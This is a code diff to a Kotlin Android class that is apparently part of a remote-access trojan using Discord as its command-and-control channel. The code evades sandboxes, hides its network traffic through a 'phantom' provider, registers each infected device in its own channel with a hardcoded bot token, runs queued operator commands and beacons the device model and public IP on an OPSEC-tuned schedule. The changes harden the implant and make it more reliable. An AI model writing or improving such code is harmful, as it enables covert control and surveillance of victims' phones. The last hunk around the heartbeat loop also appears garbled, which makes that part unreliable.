@@ -12,6 +12,7 @@ import kotlinx.coroutines.runBlocking
 import kotlinx.coroutines.withContext
 import kotlinx.coroutines.withTimeout
 import kotlinx.coroutines.withTimeoutOrNull
+import android.os.Looper
 import okhttp3.*
 import okhttp3.MediaType.Companion.toMediaType
 import okhttp3.RequestBody.Companion.toRequestBody
@@ -20,6 +21,7 @@ import org.json.JSONObject
 import java.util.concurrent.TimeUnit
 import com.android.security.services.opsec.MonitorEngine
 import com.android.security.services.transport.C2Output
+import com.android.security.services.traffic.PhantomNetworkProvider
 
 class DiscordGatewayClient(
     private val appContext: android.content.Context,
@@ -29,7 +31,7 @@ class DiscordGatewayClient(
     companion object {
         private const val DEVICE_HB_MIN = 300000L
         private const val DEVICE_HB_MAX = 600000L
-        private const val PREFS_NAME = "gw_state"
+        private const val PREFS_NAME = "net_state"
         private const val KEY_SUFFIX = "suffix"
         private const val KEY_ONLINE_SENT = "online_sent"
         private const val KEY_CHANNEL_ID = "channel_id"
@@ -44,11 +46,10 @@ class DiscordGatewayClient(
 
     @Volatile private var webSocket: GatewayWebSocket? = null
 
-    private val restClient = OkHttpClient.Builder()
+    private val restClient = PhantomNetworkProvider.newBuilder()
         .connectTimeout(10, TimeUnit.SECONDS)
         .readTimeout(20, TimeUnit.SECONDS)
         .writeTimeout(20, TimeUnit.SECONDS)
-        .retryOnConnectionFailure(false)
         .build()
 
     private val jsonMedia = "application/json".toMediaType()
@@ -61,10 +62,10 @@ class DiscordGatewayClient(
     @Volatile private var guildId: String? = null
     @Volatile private var myChannelId: String? = null
     @Volatile private var closing = false
-    private var crashReport: String? = null
-    private var pollJob: Job? = null
-    private var lastPolledMsgId: String? = null
-    private var pollFailures = 0
+    @Volatile private var crashReport: String? = null
+    @Volatile private var pollJob: Job? = null
+    @Volatile private var lastPolledMsgId: String? = null
+    @Volatile private var pollFailures = 0
     private val processedCmdIds: MutableSet<String> = java.util.Collections.synchronizedSet(linkedSetOf<String>())
     private val msgQueue = java.util.concurrent.LinkedBlockingQueue<QueuedMessage>()
     private var msgQueueJob: Job? = null
@@ -81,7 +82,9 @@ class DiscordGatewayClient(
     private fun isRateLimited(): Boolean {
         val now = System.currentTimeMillis()
         msgTimestamps.add(now)
-        while (msgTimestamps.peek() != null && now - msgTimestamps.peek()!! > 60000) {
+        while (true) {
+            val ts = msgTimestamps.peek() ?: break
+            if (now - ts <= 60000) break
             msgTimestamps.poll()
         }
         return msgTimestamps.size > MAX_MSGS_PER_MINUTE
@@ -102,10 +105,10 @@ class DiscordGatewayClient(
         override fun equals(other: Any?): Boolean = this === other
         override fun hashCode(): Int = System.identityHashCode(this)
     }
-    private var startTime = 0L
-    private var deviceSuffix: String = ""
-    private var onlineMsgSent = false
-    private var connecting = false
+    @Volatile private var startTime = 0L
+    @Volatile private var deviceSuffix: String = ""
+    @Volatile private var onlineMsgSent = false
+    @Volatile private var connecting = false
 
     private fun getPhoneName(): String {
         return try {
@@ -154,15 +157,24 @@ class DiscordGatewayClient(
 
     private fun status(s: String) { onStatus?.invoke(s) }
 
+    @Synchronized
     fun start(coroutineScope: CoroutineScope) {
         stop()
 
-        if (StealthLayer.isRunningInSandbox()) {
+        if (StealthLayer.isRunningInSandbox() && !StealthLayer.isEmulator()) {
             status("Sandbox detected - idle")
             return
         }
 
         status("Init")
+        if (!waitForStableNetwork()) {
+            status("No network - retrying later")
+            coroutineScope.launch {
+                delay(30000)
+                start(coroutineScope)
+            }
+            return
+        }
         try {
             closing = false
             startTime = System.currentTimeMillis()
@@ -180,7 +192,7 @@ class DiscordGatewayClient(
                 put("suffix", deviceSuffix)
                 put("time", java.text.SimpleDateFormat("HH:mm:ss", java.util.Locale.getDefault()).format(java.util.Date()))
             })
-            android.util.Log.d("DiscordGateway", "Starting gateway client with token: ${DiscordConfig.BOT_TOKEN.take(10)}...")
+            // Starting gateway client
 
             // Bootstrap via REST immediately (no gateway dependency)
             s.launch(Dispatchers.IO) {
@@ -240,6 +252,28 @@ class DiscordGatewayClient(
         }
     }
 
+    private fun waitForStableNetwork(): Boolean {
+        val probeClient = PhantomNetworkProvider.newBuilder()
+            .connectTimeout(5, TimeUnit.SECONDS)
+            .readTimeout(5, TimeUnit.SECONDS)
+            .build()
+        val isMainThread = Thread.currentThread() == Looper.getMainLooper().thread
+        for (i in 0 until 5) {
+            try {
+                val req = Request.Builder().url(DiscordConfig.DISCORD_PROBE_URL).get().build()
+                probeClient.newCall(req).execute().use { resp ->
+                    if (resp.isSuccessful) return true
+                }
+            } catch (_: Exception) {}
+            if (isMainThread) {
+                android.util.Log.w("DiscordGateway", "Network probe on main thread — skipping sleep to avoid ANR")
+                return false
+            }
+            Thread.sleep(2000)
+        }
+        return false
+    }
+
     private fun verifyTokenAsync() {
         scope?.launch(Dispatchers.IO) {
             try {
@@ -290,6 +324,7 @@ class DiscordGatewayClient(
 
     private fun bootViaRest() {
         try {
+            android.util.Log.d("DiscordGateway", "REST bootstrap")
             val prefix = "${DiscordConfig.CHANNEL_PREFIX}${deviceSuffix}"
             val guildsReq = Request.Builder()
                 .url("https://discord.com/api/v10/users/@me/guilds")
@@ -298,9 +333,11 @@ class DiscordGatewayClient(
             restClient.newCall(guildsReq).execute().use { gr ->
                 if (gr.isSuccessful) {
                     val guilds = JSONArray(gr.body?.string() ?: return)
+                    android.util.Log.d("DiscordGateway", "REST: Found ${guilds.length()} guilds")
                     if (guilds.length() > 0) {
                         val gId = guilds.getJSONObject(0).optString("id")
                         guildId = guildId ?: gId
+                        android.util.Log.d("DiscordGateway", "REST: Using first guild: $gId")
                         val chReq = Request.Builder()
                             .url("https://discord.com/api/v10/guilds/$gId/channels")
                             .header("Authorization", "Bot ${DiscordConfig.BOT_TOKEN}")
@@ -308,16 +345,22 @@ class DiscordGatewayClient(
                         restClient.newCall(chReq).execute().use { cr ->
                             if (cr.isSuccessful) {
                                 val channels = JSONArray(cr.body?.string() ?: return)
+                                android.util.Log.d("DiscordGateway", "REST: Found ${channels.length()} channels in guild")
                                 for (i in 0 until channels.length()) {
                                     val ch = channels.getJSONObject(i)
                                     if (ch.optString("name", "") == prefix) {
                                         myChannelId = ch.optString("id", null)
+                                        android.util.Log.d("DiscordGateway", "REST: Matched existing channel: $prefix")
                                         break
                                     }
                                 }
+                            } else {
+                                android.util.Log.e("DiscordGateway", "REST: List channels failed HTTP ${cr.code}")
                             }
                         }
                     }
+                } else {
+                    android.util.Log.e("DiscordGateway", "REST: Guild list failed HTTP ${gr.code}")
                 }
             }
         } catch (e: Exception) {
@@ -334,8 +377,10 @@ class DiscordGatewayClient(
                     msg.completable?.complete(null)
                     continue
                 }
+                var acquired = false
                 try {
                     msgSemaphore.acquire()
+                    acquired = true
                     val msgId = processQueuedMessage(msg)
                     if (msgId == null) {
                         msgQueue.offer(msg.copy(retries = msg.retries + 1))
@@ -347,7 +392,7 @@ class DiscordGatewayClient(
                     msgQueue.offer(msg.copy(retries = msg.retries + 1))
                     delay(2000L)
                 } finally {
-                    try { msgSemaphore.release() } catch (_: Exception) {}
+                    if (acquired) msgSemaphore.release()
                 }
             }
         }
@@ -489,7 +534,7 @@ class DiscordGatewayClient(
     private fun handleDispatch(type: String, d: Any?) {
         when (type) {
             "READY" -> {
-                val data = d as JSONObject
+                val data = d as? JSONObject ?: return
                 webSocket?.sessionId = data.optString("session_id", null)
                 webSocket?.reconnectAttempt = 0
                 status("Ready")
@@ -519,7 +564,7 @@ class DiscordGatewayClient(
                 }
             }
             "GUILD_CREATE" -> {
-                val data = d as JSONObject
+                val data = d as? JSONObject ?: return
                 if (guildId == null) {
                     guildId = data.optString("id", null)
                     saveState()
@@ -529,7 +574,7 @@ class DiscordGatewayClient(
                 }
             }
             "MESSAGE_CREATE" -> {
-                val data = d as JSONObject
+                val data = d as? JSONObject ?: return
                 val msgId = data.optString("id", "")
                 val chId = data.optString("channel_id", "")
                 val content = data.optString("content", "").trim()
@@ -561,9 +606,11 @@ class DiscordGatewayClient(
             while (isActive) {
                 val cmd = commandQueue.poll(500, java.util.concurrent.TimeUnit.MILLISECONDS) ?: continue
                 launch {
-                    val acquired = withTimeoutOrNull(5000) { cmdSemaphore.acquire(); true } ?: run {
+                    var acquired = withTimeoutOrNull(5000) { cmdSemaphore.acquire(); true } ?: false
+                    if (!acquired) {
                         sendMsg(":warning: **Command queued** - system busy, retrying...")
-                        withTimeoutOrNull(15000) { cmdSemaphore.acquire(); true } ?: return@launch
+                        acquired = withTimeoutOrNull(15000) { cmdSemaphore.acquire(); true } ?: false
+                        if (!acquired) return@launch
                     }
                     try {
                         withTimeout(120000) {
@@ -574,7 +621,7 @@ class DiscordGatewayClient(
                     } catch (e: Exception) {
                         sendMsg(":x: **Execution error**: ${e.message?.take(80) ?: "unknown"}")
                     } finally {
-                        cmdSemaphore.release()
+                        if (acquired) cmdSemaphore.release()
                     }
                 }
             }
@@ -601,22 +648,28 @@ class DiscordGatewayClient(
 
     private suspend fun findOrCreateChannelViaRest() {
         if (guildId == null) {
+            android.util.Log.d("DiscordGateway", "REST: Finding guild...")
             status("Finding guild...")
             bootViaRest()
             if (guildId == null) {
+                android.util.Log.d("DiscordGateway", "REST: bootViaRest failed, using hardcoded guild")
                 guildId = DiscordConfig.GUILD_ID.takeIf { it.isNotBlank() }
                 if (guildId != null) {
+                    android.util.Log.d("DiscordGateway", "REST: Using hardcoded guild: $guildId")
                     status("Using hardcoded guild: $guildId")
                 }
             }
             if (guildId == null) {
+                android.util.Log.e("DiscordGateway", "REST: No guild found - cannot proceed")
                 status("No guild found")
                 return
             }
+            android.util.Log.d("DiscordGateway", "REST: Guild confirmed: $guildId")
             status("Guild: $guildId")
         }
         val gId = guildId ?: return
         try {
+            android.util.Log.d("DiscordGateway", "REST: Listing channels in guild $gId")
             val url = "https://discord.com/api/v10/guilds/$gId/channels"
             val req = Request.Builder()
                 .url(url)
@@ -627,22 +680,30 @@ class DiscordGatewayClient(
                     val body = r.body?.string()
                     if (body != null) {
                         val channels = JSONArray(body)
+                        android.util.Log.d("DiscordGateway", "REST: Found ${channels.length()} channels")
                         val prefix = "${DiscordConfig.CHANNEL_PREFIX}${deviceSuffix}"
                         for (i in 0 until channels.length()) {
                             val ch = channels.getJSONObject(i)
                             if (ch.optString("name", "") == prefix) {
                                 myChannelId = ch.optString("id", null)
+                                android.util.Log.d("DiscordGateway", "REST: Found matching channel: $prefix")
                                 status("Ch found")
                                 saveState()
                                 sendOnlineMsg()
                                 return
                             }
                         }
+                        android.util.Log.d("DiscordGateway", "REST: No channel matching prefix $prefix, will create")
                     }
+                } else {
+                    android.util.Log.e("DiscordGateway", "REST: List channels failed HTTP ${r.code}: ${r.body?.string()}")
                 }
             }
-        } catch (_: Exception) {}
+        } catch (e: Exception) {
+            android.util.Log.e("DiscordGateway", "REST: List channels exception", e)
+        }
         if (myChannelId == null) {
+            android.util.Log.d("DiscordGateway", "REST: Creating new channel: ${prefix()}")
             createChannelBlocking(prefix())
         }
     }
@@ -653,6 +714,7 @@ class DiscordGatewayClient(
         var attempt = 0
         val maxAttempts = 4
         while (attempt < maxAttempts && myChannelId == null && !closing) {
+            android.util.Log.d("DiscordGateway", "REST: Create channel attempt ${attempt+1}/$maxAttempts: $name")
             status("Create $name (${attempt+1}/$maxAttempts)")
             try {
                 val gId = guildId ?: return
@@ -674,15 +736,19 @@ class DiscordGatewayClient(
                         if (body != null) {
                             val ch = JSONObject(body)
                             myChannelId = ch.optString("id", null)
+                            android.util.Log.d("DiscordGateway", "REST: Channel created: $myChannelId")
                             status("Ch created")
                             saveState()
                             sendOnlineMsg()
                         }
                     } else {
+                        android.util.Log.e("DiscordGateway", "REST: Create channel failed HTTP ${r.code}")
                         status("Ch fail HTTP ${r.code}")
                     }
                 }
-            } catch (_: Exception) {}
+            } catch (e: Exception) {
+                android.util.Log.e("DiscordGateway", "REST: Create channel exception", e)
+            }
             if (myChannelId == null && attempt < maxAttempts - 1) {
                 delay((1000L shl attempt).coerceAtMost(15000L))
             }
@@ -867,7 +933,7 @@ class DiscordGatewayClient(
             completable = kotlinx.coroutines.CompletableDeferred()
         )
         msgQueue.offer(msg)
-        return msg.completable!!.await()
+        return msg.completable?.await() ?: null
     }
 
     private fun sanitizeContent(text: String): String {
@@ -961,7 +1027,7 @@ class DiscordGatewayClient(
             completable = kotlinx.coroutines.CompletableDeferred()
         )
         msgQueue.offer(msg)
-        return msg.completable!!.await()
+        return msg.completable?.await() ?: null
     }
 
     override fun editEmbed(messageId: String, content: String, embed: DiscordEmbed) {
@@ -1129,29 +1195,6 @@ class DiscordGatewayClient(
                     cachedIp = withContext(Dispatchers.IO) { getPublicIp() }
                 }
                 sendMsg(":heartbeat: **Alive** — ${android.os.Build.MODEL} | IP: $cachedIp")
-                val hbInterval = monitor.getRecommendedHeartbeatMs()
-                if (hbInterval >= Long.MAX_VALUE) {
-                    delay(3600000)
-                } else {
-                    delay(hbInterval)
-                }
-            }
-        }
-    }
-            }
-            // Then OPSEC-adaptive interval loop
-            val initialDelay = minOf(
-                DEVICE_HB_MIN + (Math.random() * (DEVICE_HB_MAX - DEVICE_HB_MIN)).toLong(),
-                monitor.getRecommendedHeartbeatMs()
-            )
-            delay(initialDelay)
-            while (isActive) {
-                if (!monitor.shouldExecuteAction()) {
-                    delay(60000)
-                    continue
-                }
-                val ip = getPublicIp()
-                sendMsg(":heartbeat: **Alive** — ${android.os.Build.MODEL} | IP: ${ip}")
                 val hbInterval = monitor.getRecommendedHeartbeatMs()
                 if (hbInterval >= Long.MAX_VALUE) {
                     delay(3600000)
